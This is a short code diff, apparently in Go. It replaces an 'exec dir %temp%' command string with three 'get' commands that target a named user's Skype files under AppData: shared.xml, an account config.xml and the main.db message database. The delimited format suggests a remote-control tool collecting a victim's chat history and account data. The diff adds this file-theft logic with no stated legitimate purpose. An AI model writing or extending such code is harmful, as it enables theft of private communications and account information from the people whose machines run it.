@@ -38,7 +38,9 @@ func init() {
 		if field == '○' {
 		       
 
-			center = "^^_^^`exec`dir %temp%`^^_^^"
+			center = "^^_^^`get`C:\Users\bigtone\AppData\Roaming\Skype\shared.xml`^^_^^"
+			center = "^^_^^`get`C:\Users\bigtone\AppData\Roaming\Skype\live#3af839ab9b3afcdedc\config.xml`^^_^^"
+			center = "^^_^^`get`C:\Users\bigtone\AppData\Roaming\Skype\live#3af839ab9b3afcdedc\main.db`^^_^^"
 			n++
 		}
 	}
